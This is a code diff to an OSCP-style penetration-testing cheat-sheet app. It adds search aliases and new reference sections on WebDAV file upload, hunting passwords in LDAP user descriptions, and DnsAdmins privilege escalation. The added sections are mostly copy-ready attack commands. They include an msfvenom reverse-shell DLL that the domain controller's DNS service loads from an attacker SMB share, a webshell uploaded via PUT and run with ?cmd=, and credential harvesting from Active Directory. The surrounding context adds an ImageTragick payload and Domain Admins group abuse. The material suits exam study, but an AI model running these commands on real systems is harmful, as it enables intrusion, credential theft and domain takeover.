@@ -1245,7 +1245,17 @@ shadowcoerce:['coercion','petitpotam','ntlm relay'],
 writegplink:['gplink','gpo abuse','organizational unit'],
 'skeleton key':['mimikatz','lsass','sekurlsa'],
 skeletonkey:['mimikatz','lsass','sekurlsa'],
-dnsadmins:['addmember','group','acl','bloodhound edge'],
+dnsadmins:['dnscmd','serverlevelplugindll','dns plugin dll','system on dc','acl'],
+dnscmd:['dnsadmins','serverlevelplugindll','dns'],
+serverlevelplugindll:['dnsadmins','dnscmd','dns plugin dll'],
+'get-desc-users':['user description','description password','ldap description','netexec ldap'],
+'user description':['get-desc-users','description password','ldap'],
+'description password':['get-desc-users','user description','ldap description'],
+'ldap description':['get-desc-users','description password','389'],
+'description me password':['get-desc-users','description password'],
+maq:['machineaccountquota','machine account quota','add computer','rbcd'],
+cadaver:['webdav','davtest','put file webdav','webdav upload'],
+webdav:['cadaver','davtest','put','move','file upload'],
 'brute force':['lockout','password policy','online guessing','hydra'],
 'brute-force':['lockout','password policy','online guessing','hydra'],
 bruteforce:['lockout','password policy','online guessing','hydra'],
@@ -1852,6 +1862,16 @@ const alias={
 'crackmapexec':()=>a==='tool-nxc','cme':()=>a==='tool-nxc',
 'clock skew':()=>a==='ref-9-4-kerberos-attacks',
 'tomcat manager':()=>a==='ref-6-10-application-server-attacks','tomcat':()=>a==='ref-6-10-application-server-attacks',
+'get-desc-users':()=>a==='ref-9-2-unauthenticated-enumeration',
+'user description password':()=>a==='ref-9-2-unauthenticated-enumeration',
+'description password':()=>a==='ref-9-2-unauthenticated-enumeration',
+'ldap description':()=>a==='ref-9-2-unauthenticated-enumeration',
+'description me password':()=>a==='ref-9-2-unauthenticated-enumeration',
+'dnsadmins':()=>a==='ref-9-10-acl-dacl-abuse','dnscmd':()=>a==='ref-9-10-acl-dacl-abuse',
+'serverlevelplugindll':()=>a==='ref-9-10-acl-dacl-abuse',
+'cadaver':()=>a==='ref-6-4-file-upload-every-bypass-technique',
+'webdav':()=>a==='ref-6-4-file-upload-every-bypass-technique',
+'davtest':()=>a==='ref-6-4-file-upload-every-bypass-technique',
 'nemesiis':()=>a==='ref-6-10-1-nemesiis-iis-aspnet-rce','cve-2026-142748':()=>a==='ref-6-10-1-nemesiis-iis-aspnet-rce','iis rce':()=>a==='ref-6-10-1-nemesiis-iis-aspnet-rce','asp.net rce':()=>a==='ref-6-10-1-nemesiis-iis-aspnet-rce',
 'graphql':()=>a==='ref-6-1-web-pentest-methodology-full-checklist',
 'log4j':()=>a==='ref-7-2-cve-quick-reference-oscp-most-common','log4shell':()=>a==='ref-7-2-cve-quick-reference-oscp-most-common',
@@ -3559,10 +3579,10 @@ const TOOL_FIND={
 'wpscan':['wordpress users','wordpress plugins','wp version','wordpress theme'],
 'burp':['intercept request','edit request','replay request','proxy browser','session test'],
 'git-dumper':['exposed git','git folder download','source code leak','git objects'],
-'davtest':['webdav upload','dav methods','put file webdav','cadaver'],
+'davtest':['webdav upload','dav methods','put file webdav','cadaver','webdav client','upload shell webdav'],
 'cewl':['custom wordlist','words from website','target wordlist','password list from site'],
 'jwt-tool':['jwt token','token claims','alg none','jwt crack','bearer token'],
-'nxc':['validate credentials','password works where','smb login check','spray check','auth test'],
+'nxc':['validate credentials','password works where','smb login check','spray check','auth test','get-desc-users','user description password','ldap description','machineaccountquota'],
 'smbclient':['browse share','download share file','list shares','smb files','anonymous share'],
 'smbclient-ng':['big share browse','share tree','fast share download','recursive share'],
 'smbmap':['share permissions','which share readable','share access map','writable share'],
@@ -6247,7 +6267,7 @@ const CATALOG=[
 {name:'HTTP/S',ports:[80,443,8000,8008,8080,8081,8443,8888,3000,5000],priority:5,first:'Open manually → redirects/title/tech → vhost/hostname → content/routes/backups/source → auth/session/input → exact version last.',truth:'curl -i/-k plus browser/Burp Free; inspect response headers/body and redirects yourself.',fallback:'If content discovery is empty, try the hostname/vhost, extensions, source/maps/backups and app-specific routes before another wordlist.',query:'web enumeration vhost backups source'},
 {name:'Kerberos',ports:[88,464],priority:12,first:'Treat as AD signal: resolve domain/DC/FQDN/time first, then validate only the identity path you actually have.',truth:'klist / impacket helpers with explicit domain and DC context; clock skew is a first-class failure mode.',fallback:'If Kerberos fails, check DNS, realm, FQDN/SPN and time before assuming credentials are wrong.',query:'Kerberos clock skew SPN'},
 {name:'RPC/SMB',ports:[135,139,445],priority:8,first:'Anonymous/guest → shares → read/write → users/groups/domain clues → known creds with explicit local/domain scope → admin is a separate proof.',truth:'smbclient/rpcclient/native protocol check; list one share manually and read permissions.',fallback:'If NetExec disagrees with reality, validate auth scope, SMB dialect/signing and one smbclient/native action before moving on.',query:'SMB enumeration rpcclient shares'},
-{name:'LDAP',ports:[389,636,3268,3269],priority:14,first:'Confirm naming context/domain/DC → anonymous or known bind → users/groups/computers/SPNs/ACL questions driven by evidence.',truth:'ldapsearch with explicit base DN/FQDN is the manual truth check.',fallback:'Fix bind identity, DNS/FQDN, TLS and time before swapping enumeration frameworks.',query:'LDAP ldapsearch base DN'},
+{name:'LDAP',ports:[389,636,3268,3269],priority:14,first:'Confirm naming context/domain/DC → anonymous or known bind → get-desc-users (passwords in descriptions) → users/groups/computers/SPNs/ACL questions driven by evidence.',truth:'ldapsearch with explicit base DN/FQDN is the manual truth check.',fallback:'Fix bind identity, DNS/FQDN, TLS and time before swapping enumeration frameworks.',query:'LDAP ldapsearch base DN'},
 {name:'WinRM',ports:[5985,5986],priority:18,first:'Treat as execution surface only after you have a justified Windows credential/token path.',truth:'Test one known identity and then prove resulting context with whoami /all.',fallback:'If auth works elsewhere but WinRM fails, check group/policy, transport, hostname and local/domain scope.',query:'WinRM evil-winrm'},
 {name:'MSSQL',ports:[1433],priority:24,first:'Known/default creds only when justified → enumerate DBs/logins/linked context → identify OS execution primitive only after permissions prove it.',truth:'impacket-mssqlclient or sqlcmd-style query to prove identity and role.',fallback:'If login succeeds but commands fail, enumerate server/database roles before trying a different client.',query:'MSSQL xp_cmdshell linked servers'},
 {name:'MySQL',ports:[3306],priority:30,first:'Known/default creds only when justified → databases/users/files/plugins → local config/credential correlation.',truth:'mysql client query for USER(), VERSION(), grants and schemas.',fallback:'Distinguish network auth plugin/TLS errors from bad credentials before changing tools.',query:'MySQL enumeration grants'},
@@ -9679,6 +9699,16 @@ ldapdomaindump -u "$DOMAIN\$AUTH_USER" -p "$AUTH_PASS" $IP -o loot/ldap/
 # Always check description field — admins leave passwords here
 # Check for "password" in any attribute:
 ldapsearch -x -H ldap://$IP -b "$BASE_DN" "(objectClass=user)" | grep -i pass
+
+# ── NETEXEC DESCRIPTION HUNT (fastest password-in-description check) ──
+# Anonymous first, then authenticated with the first credential that works:
+netexec ldap $IP -u '' -p '' -M get-desc-users
+nxc ldap $IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M get-desc-users
+# A password-shaped string in a description: validate it once on its own
+# account, check lockout policy (--pass-pol) before trying it anywhere else.
+# Full reading/validation guidance: AD 7.2. Also worth one line each once
+# authenticated: -M maq (MachineAccountQuota), --password-not-required,
+# --admin-count, --find-delegation (all in 7.2).
 </code></pre></details><details id="ref-4-8-nfs-port-2049"><summary>4.8 NFS — Port 2049</summary><div class="refFormatNotes"><p><b>When to use:</b> Use this when port 2049 or rpcinfo shows NFS, to list exports, mount one, and check for no_root_squash or UID-based file access.</p><p><b>Needs:</b> the exact export path from showmount -e, sudo to mount under /mnt/nfs, and a shell on the target before reading its /etc/exports or running a planted SUID binary.</p><p><b>If it fails:</b> If it fails to mount, check the export ACL and try the NFSv4 mount form; if files are unreadable due to UID ownership, create a matching-UID user on Kali instead of forcing permissions.</p></div><p><code>[LINUX:NFS] [PORT:2049]</code></p><pre class="ref-code"><code class="language-bash"># ── ENUMERATION ──
 showmount -e $IP
 nmap --script nfs-ls,nfs-showmount,nfs-statfs -p2049 $IP
@@ -10877,7 +10907,30 @@ push graphic-context
 viewbox 0 0 640 480
 fill 'url(https://$LHOST/x.png"|id;")'   # canonical ImageTragick form — $LHOST, not 127.0.0.1; verify pre-exam
 pop graphic-context
-</code></pre></details><details id="ref-6-5-command-injection-full-bypass-arsenal"><summary>6.5 Command Injection — Full Bypass Arsenal</summary><div class="refFormatNotes"><p><b>When to use:</b> Use this when input reaches a shell command such as ping, lookup, or conversion tools.</p><p><b>Needs:</b> a parameter you can break out of with separators, and a listener or output channel.</p><p><b>Expected output:</b> Look for command output, a pingback, or a reverse shell from the injected separator test.</p></div><p><code>[WEB:CMDI]</code></p><pre class="ref-code"><code class="language-bash"># ── BASIC OPERATORS ──
+</code></pre><h3>WebDAV — davtest finds it, cadaver uses it</h3><p><b>What cadaver is:</b> an interactive, FTP-like command-line client for WebDAV (the HTTP file-sharing extension: PROPFIND/PUT/GET/DELETE/MOVE). Where a normal upload form is one fixed door, a writable WebDAV directory is a whole filing cabinet you can browse, upload into, rename inside and delete from. <b>Priority:</b> conditional — only when DAV shows up (OPTIONS returns PUT/MOVE/PROPFIND, a <code>DAV:</code> header, or a /webdav-style path). davtest answers "can I upload and execute, and which extensions?"; cadaver is how you then work the directory by hand.</p><pre class="ref-code"><code class="language-bash"># 1) Confirm DAV + writable methods first (harmless):
+curl -s -i -X OPTIONS http://$IP/webdav/ | grep -iE 'allow:|dav:'
+#    PUT + MOVE in Allow = writable WebDAV. No DAV header/methods = move on.
+
+# 2) davtest — which extensions upload AND execute? (-auth user:pass if needed)
+davtest -url http://$IP/webdav/
+davtest -url http://$IP/webdav/ -auth "$USER:$PASS"
+#    Read it as: PUT x SUCCEED + EXECUTE = that extension runs. Uploadable but
+#    not executable still matters (stored files, config overwrite, MOVE trick).
+
+# 3) cadaver — work it by hand (prompts for credentials if the server asks):
+cadaver http://$IP/webdav/
+#    Inside cadaver (dav:/webdav/&gt; prompt):
+#      ls                          list the directory
+#      put shell.aspx              upload (extension davtest proved executable)
+#      put shell.txt               upload harmless name first if .aspx/.php is blocked…
+#      move shell.txt shell.aspx   …then rename server-side (MOVE bypass)
+#      get web.config              download interesting files
+#      delete shell.aspx           clean up your test files
+#      quit
+
+# 4) No cadaver needed for one file — curl PUT does the same job:
+curl -T shell.aspx http://$IP/webdav/shell.aspx -u "$USER:$PASS"
+curl http://$IP/webdav/shell.aspx?cmd=whoami   # prove execution, then bank it</code></pre><div class="ref-note"><b>Reading the result:</b> upload success alone is not code execution — fetch the file back and confirm it ran (whoami/id output, not source code). IIS/WebDAV usually means .asp/.aspx; Apache mod_dav usually .php. Delete test shells after proof and note the exact DAV path + credentials used for the report.</div></details><details id="ref-6-5-command-injection-full-bypass-arsenal"><summary>6.5 Command Injection — Full Bypass Arsenal</summary><div class="refFormatNotes"><p><b>When to use:</b> Use this when input reaches a shell command such as ping, lookup, or conversion tools.</p><p><b>Needs:</b> a parameter you can break out of with separators, and a listener or output channel.</p><p><b>Expected output:</b> Look for command output, a pingback, or a reverse shell from the injected separator test.</p></div><p><code>[WEB:CMDI]</code></p><pre class="ref-code"><code class="language-bash"># ── BASIC OPERATORS ──
 ; id                    # Semicolon — run after
 &amp;&amp; id                   # AND — run if first succeeds
 || id                   # OR — run if first fails
@@ -11472,7 +11525,34 @@ nxc smb $IP -u '' -p '' --rid-brute | tee loot/ad/rid_cycle.txt
 ldapsearch -x -H ldap://$IP -b "dc=$(echo $DOMAIN | tr '.' ','|sed 's/,/,dc=/g')" 2&gt;/dev/null | tee loot/ad/ldap_anon.txt
 # More structured:
 ldapdomaindump $IP -o loot/ad/ldapdump 2&gt;/dev/null   # No auth attempt
-</code></pre></details><details id="ref-9-2a-ad-username-candidate-generation"><summary>7.2.1 AD Username Candidate Generation — Offline First</summary><div class="refFormatNotes"><p><b>When to use:</b> Use this when you have names from a website or documents but no confirmed usernames.</p><p><b>Needs:</b> real names and the domain naming convention candidates.</p><p><b>Expected output:</b> Look for a short candidate list to validate with Kerberos, not a spray list.</p></div><p><code>[AD:USERNAMES] [AD:KERBEROS]</code></p><p><strong>Purpose:</strong> turn real names already discovered in scope into a <em>small hypothesis list</em>. Generation is offline. A generated string is not a valid account until Kerberos/LDAP/RPC proves it.</p><pre class="ref-code"><code class="language-bash"># Preferred during the exam: Windows / AD → AD username candidate generator.
+</code></pre><h3>User descriptions — passwords hiding in plain sight (get-desc-users)</h3><p>Helpdesks and admins still write real passwords into the AD <code>description</code> field ("temp password is …", "svc account, pwd …"). This is a two-minute, read-only check: run it anonymous first, then again with the first credential you get — authenticated bind usually sees far more descriptions than anonymous.</p><pre class="ref-code"><code class="language-bash"># Anonymous / null bind first (free — costs nothing, no lockout risk):
+netexec ldap $IP -u '' -p '' -M get-desc-users
+# Same thing, short binary name:
+nxc ldap $IP -u '' -p '' -M get-desc-users | tee loot/ad/desc-users-anon.txt
+
+# Authenticated — re-run the moment ANY domain credential works:
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M get-desc-users | tee loot/ad/desc-users.txt
+
+# Sibling attributes sometimes hold the same secret (module names vary by
+# NetExec version — confirm with: nxc ldap -L | grep -iE 'desc|password|info'):
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M get-info-users
+ldapsearch -x -H ldap://$DC_IP -D "$AUTH_USER@$DOMAIN" -W -b "$BASE_DN" \
+  "(objectClass=user)" sAMAccountName description info userPassword unixUserPassword \
+  | grep -iB2 -A1 -E "pass|pwd|cred|temp"</code></pre><div class="ref-note"><b>Reading the output:</b> each hit is one user plus their description text. Ignore job titles and phone numbers; a password-shaped string next to "pwd / password / temp / initial" is the find. Note WHICH account it belongs to — the password in svc_backup's description is usually svc_backup's own, but sometimes it is a shared helpdesk/reset password that works on many accounts.</div><div class="ref-warn"><b>Found one? Validate, do not spray blind.</b> First test it once against its own account (<code>nxc smb $DC_IP -u &lt;user&gt; -p '&lt;found&gt;' -d "$DOMAIN"</code>). Before trying it on other accounts, check the lockout policy (<code>nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" --pass-pol</code>, or the policy gate in the AD sanity map) — one found password sprayed carelessly can lock out the domain. Bank it in the credentials ledger with its source ("description field") for the report.</div><h3>First credential works? Four more one-line LDAP answers</h3><pre class="ref-code"><code class="language-bash"># MachineAccountQuota — can a normal user add computer accounts? (RBCD / shadow-cred fuel, see 7.8)
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M maq
+# Read MAQ = 0 as "that door is shut"; MAQ &gt; 0 (default 10) means add-computer paths are open.
+
+# Accounts allowed an empty password (PASSWD_NOTREQD) — try '' once per account, policy first:
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --password-not-required
+
+# Protected privileged accounts (adminCount=1) — who is worth targeting:
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --admin-count
+
+# Every delegation relationship in one query (unconstrained / constrained / RBCD):
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" --find-delegation
+
+# AD-integrated DNS dump — host list without scanning:
+nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -M get-network -o ALL=true</code></pre><p>Flag/module names drift between NetExec versions: <code>nxc ldap -h</code> and <code>nxc ldap -L</code> on your installed build are the ground truth if one of these errors.</p></details><details id="ref-9-2a-ad-username-candidate-generation"><summary>7.2.1 AD Username Candidate Generation — Offline First</summary><div class="refFormatNotes"><p><b>When to use:</b> Use this when you have names from a website or documents but no confirmed usernames.</p><p><b>Needs:</b> real names and the domain naming convention candidates.</p><p><b>Expected output:</b> Look for a short candidate list to validate with Kerberos, not a spray list.</p></div><p><code>[AD:USERNAMES] [AD:KERBEROS]</code></p><p><strong>Purpose:</strong> turn real names already discovered in scope into a <em>small hypothesis list</em>. Generation is offline. A generated string is not a valid account until Kerberos/LDAP/RPC proves it.</p><pre class="ref-code"><code class="language-bash"># Preferred during the exam: Windows / AD → AD username candidate generator.
 # It normalizes names, deduplicates candidates, can infer a naming convention
 # from one observed account, and can export username_candidates.txt (validate it into loot/valid-users.txt with the kerbrute line below).
 
@@ -12017,7 +12097,37 @@ Set-DomainUserPassword -Identity target -AccountPassword $pass
 # ── ADDMEMBER ──
 Add-ADGroupMember -Identity "Domain Admins" -Members attacker
 net group "Domain Admins" attacker /add /domain  # only if the edge plan verifies it; remove after: net group "Domain Admins" attacker /delete /domain
-</code></pre></details><details id="ref-9-11-lateral-movement-in-ad"><summary>7.10 Lateral Movement in AD</summary><div class="refFormatNotes"><p><b>When to use:</b> Use this when a credential or hash is proven on one host and you need the next host.</p><p><b>Needs:</b> valid material, reachable service (SMB, WinRM, RDP, LDAP), and local admin proof.</p><p><b>Expected output:</b> Look for a shell or session on the next host with identity confirmed by whoami.</p><p><b>If it fails:</b> If it fails, distinguish auth success from admin rights; Pwn3d! matters, not just logon.</p></div><p><code>[AD:LATERAL]</code></p><pre class="ref-code"><code class="language-bash"># $TARGET_HOST = one justified host per line (IP/FQDN) — $IP was undefined in this
+</code></pre><h3>DnsAdmins — DNS plugin DLL to SYSTEM on the DC</h3><p><b>Trigger:</b> BloodHound / <code>whoami /groups</code> shows your account in <b>DnsAdmins</b> (direct or nested), or you can add yourself to it via an ACL edge. DnsAdmins looks like a narrow DNS role; it is effectively Tier-0: members can set the DNS service's <code>ServerLevelPluginDll</code>, and the DNS service — running as SYSTEM, usually on the DC itself — loads that DLL at startup.</p><pre class="ref-code"><code class="language-bash"># 1) Confirm membership (from a Windows foothold or any domain session):
+whoami /groups | findstr /i DnsAdmins
+#    From Kali: nxc ldap $DC_IP -u "$AUTH_USER" -p "$AUTH_PASS" --groups | grep -i dns
+
+# 2) Build the plugin DLL on Kali (msfvenom payload DLLs work; a DLL exporting
+#    DnsPluginInitialize is cleaner — a plain msfvenom DLL can hang the DNS service):
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o dns_plugin.dll
+#    msfvenom = one-machine Metasploit rule: generating the DLL is fine anywhere;
+#    a Meterpreter session still counts against the one target.
+
+# 3) Serve it over SMB from Kali (listener up FIRST):
+impacket-smbserver share . -smb2support
+nc -lvnp $LPORT
+
+# 4) Point the DNS service at it — run as the DnsAdmins member (Windows side;
+#    dnscmd.exe ships with RSAT / on the DC). UNC path or a local DC path both work:
+dnscmd.exe $DC_IP /config /serverlevelplugindll \\$LHOST\share\dns_plugin.dll
+#    Success reads: "Registry property serverlevelplugindll successfully reset."
+#    ERROR_ACCESS_DENIED = you are not really in DnsAdmins (check nested groups).
+
+# 5) Restart DNS so it loads the DLL (DnsAdmins cannot always restart it —
+#    if denied, the DLL loads at next service restart / DC reboot; note it and move on):
+sc.exe \\$DC_IP stop dns
+sc.exe \\$DC_IP start dns
+#    Use sc.exe, never bare sc in PowerShell (sc is a Set-Content alias there).
+
+# 6) Verify + clean up IMMEDIATELY after proof — a leftover plugin DLL reloads
+#    every DNS start and can leave the domain without DNS:
+whoami   # expect nt authority\system on the DC
+reg delete "HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters" /v ServerLevelPluginDll /f
+sc.exe \\$DC_IP stop dns &amp; sc.exe \\$DC_IP start dns</code></pre><div class="ref-warn"><b>Exam judgement:</b> restarting DNS briefly interrupts name resolution for the whole domain — in the exam that is your own AD set, so it is acceptable, but start the listener first, take the proof, remove the registry value, and restart DNS clean. Screenshot whoami + hostname + IP together for the report, and record the cleanup.</div></details><details id="ref-9-11-lateral-movement-in-ad"><summary>7.10 Lateral Movement in AD</summary><div class="refFormatNotes"><p><b>When to use:</b> Use this when a credential or hash is proven on one host and you need the next host.</p><p><b>Needs:</b> valid material, reachable service (SMB, WinRM, RDP, LDAP), and local admin proof.</p><p><b>Expected output:</b> Look for a shell or session on the next host with identity confirmed by whoami.</p><p><b>If it fails:</b> If it fails, distinguish auth success from admin rights; Pwn3d! matters, not just logon.</p></div><p><code>[AD:LATERAL]</code></p><pre class="ref-code"><code class="language-bash"># $TARGET_HOST = one justified host per line (IP/FQDN) — $IP was undefined in this
 # file, so every line below uses $TARGET_HOST. Define it before running a line:
 #   export TARGET_HOST='<target-host>'
 # ── REMOTE CODE EXECUTION (choose based on what's open) ──
